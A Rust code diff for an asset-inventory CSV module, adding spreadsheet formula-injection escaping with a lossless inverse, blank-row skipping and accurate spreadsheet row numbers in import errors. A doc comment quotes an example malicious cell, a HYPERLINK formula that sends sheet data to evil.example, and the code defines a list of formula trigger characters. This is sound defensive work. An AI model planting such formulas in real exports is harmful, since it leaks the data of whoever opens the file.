@@ -22,6 +22,8 @@
 //! able to say "your data is yours, here it is". A filtered export is that
 //! sentence in working form.
 
+use std::borrow::Cow;
+
 use chrono::NaiveDate;
 
 use crate::models::asset::{Asset, AssetStatus, AssetType};
@@ -61,8 +63,57 @@ pub fn header() -> Vec<&'static str> {
         .collect()
 }
 
-/// One asset as an export row, in [`header`] order.
+/// The first character of a cell that makes a spreadsheet evaluate it as a
+/// formula. Excel, LibreOffice and Google Sheets all do: a device note reading
+/// `=HYPERLINK("https://evil.example/?"&A2,"Details")` would run, with the
+/// rest of the sheet as its argument, on the machine of whoever opened the
+/// export (CSV injection). Tab and carriage return are on the list because
+/// some spreadsheets strip leading whitespace before deciding.
+pub const FORMULA_TRIGGERS: &[char] = &['=', '+', '-', '@', '\t', '\r'];
+
+/// Whether a spreadsheet would read `value`, once [`escape_cell`] has had its
+/// say, as a formula. Leading apostrophes are looked through, so a value that
+/// already starts with one gains another and the round trip stays exact.
+fn reads_as_formula(value: &str) -> bool {
+    value.trim_start_matches('\'').starts_with(FORMULA_TRIGGERS)
+}
+
+/// A value as it is written into a spreadsheet-bound CSV cell: prefixed with
+/// an apostrophe, the spreadsheet convention for "this is text", whenever a
+/// spreadsheet would otherwise evaluate it. Everything else is untouched.
+///
+/// [`unescape_cell`] is its exact inverse, so export → import is lossless for
+/// every string, including ones that genuinely start with `'=`.
+pub fn escape_cell(value: &str) -> Cow<'_, str> {
+    if reads_as_formula(value) {
+        Cow::Owned(format!("'{value}"))
+    } else {
+        Cow::Borrowed(value)
+    }
+}
+
+/// The inverse of [`escape_cell`]: drop the one apostrophe it adds, and only
+/// where it would have added it.
+pub fn unescape_cell(cell: &str) -> &str {
+    match cell.strip_prefix('\'') {
+        Some(rest) if reads_as_formula(rest) => rest,
+        _ => cell,
+    }
+}
+
+/// One asset as an export row, in [`header`] order, every cell passed through
+/// [`escape_cell`] so the file is safe to open in a spreadsheet.
 pub fn row(asset: &Asset) -> Vec<String> {
+    raw_row(asset)
+        .into_iter()
+        .map(|cell| match escape_cell(&cell) {
+            Cow::Borrowed(_) => cell,
+            Cow::Owned(escaped) => escaped,
+        })
+        .collect()
+}
+
+fn raw_row(asset: &Asset) -> Vec<String> {
     let s = |v: &Option<String>| v.clone().unwrap_or_default();
     vec![
         s(&asset.asset_tag),
@@ -146,6 +197,10 @@ pub struct CsvRowError {
 /// nobody needs would be hostile. Missing columns are also fine: a file with
 /// only `serial_number,status` is a perfectly good bulk status update.
 ///
+/// A row whose every cell is empty is skipped like a blank line: it is what a
+/// spreadsheet writes for a row whose contents were deleted, and reporting
+/// three hundred of them as "cannot be matched" buries the real errors.
+///
 /// Returns rows and per-row errors together, because a partial file is normal
 /// and the operator needs to see both what will import and what will not.
 pub fn parse(bytes: &[u8]) -> (Vec<AssetCsvRow>, Vec<CsvRowError>) {
@@ -157,8 +212,12 @@ pub fn parse(bytes: &[u8]) -> (Vec<AssetCsvRow>, Vec<CsvRowError>) {
         .trim(csv::Trim::All)
         .from_reader(bytes);
 
+    let mut rows_of = SpreadsheetRows::new(bytes);
     let headers: Vec<String> = match reader.headers() {
-        Ok(h) => h.iter().map(|s| s.to_ascii_lowercase()).collect(),
+        Ok(h) => {
+            rows_of.consumed(h);
+            h.iter().map(|s| s.to_ascii_lowercase()).collect()
+        }
         Err(e) => {
             errors.push(CsvRowError {
                 line: 1,
@@ -195,24 +254,36 @@ pub fn parse(bytes: &[u8]) -> (Vec<AssetCsvRow>, Vec<CsvRowError>) {
         return (rows, errors);
     }
 
-    for (i, record) in reader.records().enumerate() {
-        // +2: one for the header, one to count from 1 like a spreadsheet does.
-        let line = i + 2;
-        let record = match record {
-            Ok(r) => r,
+    let mut record = csv::StringRecord::new();
+    loop {
+        let before = reader.position().byte();
+        let read = reader.read_record(&mut record);
+        let after = reader.position().clone();
+        match read {
+            Ok(true) => {}
+            Ok(false) => break,
             Err(e) => {
                 errors.push(CsvRowError {
-                    line,
+                    line: rows_of.row_ending_at(&after, 0),
                     message: e.to_string(),
                 });
+                rows_of.unreadable();
+                if after.byte() == before {
+                    break; // the reader cannot move past it
+                }
                 continue;
             }
-        };
+        }
+        let line = rows_of.row_ending_at(&after, line_breaks(&record));
+        rows_of.consumed(&record);
+        if record.iter().all(|cell| cell.trim().is_empty()) {
+            continue;
+        }
         let get = |idx: Option<usize>| -> Option<String> {
             idx.and_then(|n| record.get(n))
                 .map(str::trim)
                 .filter(|v| !v.is_empty())
-                .map(str::to_string)
+                .map(|v| unescape_cell(v).to_string())
         };
 
         let mut row = AssetCsvRow {
@@ -302,6 +373,77 @@ pub fn parse(bytes: &[u8]) -> (Vec<AssetCsvRow>, Vec<CsvRowError>) {
     }
 
     (rows, errors)
+}
+
+/// Turns the CSV reader's file line numbers into the row numbers a
+/// spreadsheet shows, so "row 47" in an error is row 47 on the operator's
+/// screen.
+///
+/// The reader skips blank lines, so counting records ("record index + 2")
+/// drifts by one for every blank line above a row. Its line count includes
+/// those, but also every line break inside a quoted cell, which a
+/// spreadsheet shows as one row — a multi-line device note would push every
+/// later error down. And the position it stamps on a record is where it
+/// started looking, before any blank lines it skipped. So: the line the
+/// record ended on (the reader's position after it, less the terminator it
+/// consumed), less the breaks inside it, gives the line it started on; less
+/// the breaks folded inside every record before it, gives its row. A file
+/// with no `\n` at all (classic Mac line endings, which the reader does not
+/// count) falls back to counting records.
+struct SpreadsheetRows<'a> {
+    bytes: &'a [u8],
+    counts_lines: bool,
+    /// Line breaks inside quoted cells of the records already read.
+    folded: u64,
+    /// Records already read, header included.
+    records: u64,
+}
+
+/// Line breaks inside a record's cells.
+fn line_breaks(record: &csv::StringRecord) -> u64 {
+    record
+        .iter()
+        .map(|cell| cell.matches('\n').count() as u64)
+        .sum()
+}
+
+impl<'a> SpreadsheetRows<'a> {
+    fn new(bytes: &'a [u8]) -> Self {
+        Self {
+            bytes,
+            counts_lines: bytes.contains(&b'\n'),
+            folded: 0,
+            records: 0,
+        }
+    }
+
+    /// The spreadsheet row of the record the reader has just finished, given
+    /// its position after the record and the line breaks inside it.
+    fn row_ending_at(&self, after: &csv::Position, breaks: u64) -> usize {
+        let row = if self.counts_lines {
+            let consumed_newline = usize::try_from(after.byte())
+                .ok()
+                .and_then(|end| end.checked_sub(1))
+                .and_then(|last| self.bytes.get(last))
+                == Some(&b'\n');
+            let ended_on = after.line() - u64::from(consumed_newline);
+            ended_on.saturating_sub(breaks).saturating_sub(self.folded)
+        } else {
+            self.records + 1
+        };
+        usize::try_from(row).unwrap_or(usize::MAX)
+    }
+
+    /// Account for a record the reader could not hand over at all.
+    fn unreadable(&mut self) {
+        self.records += 1;
+    }
+
+    /// Account for a record the reader has handed over.
+    fn consumed(&mut self, record: &csv::StringRecord) {
+        self.records += 1;
+        self.folded += line_breaks(record);
+    }
 }
 
 struct ImportColumns {
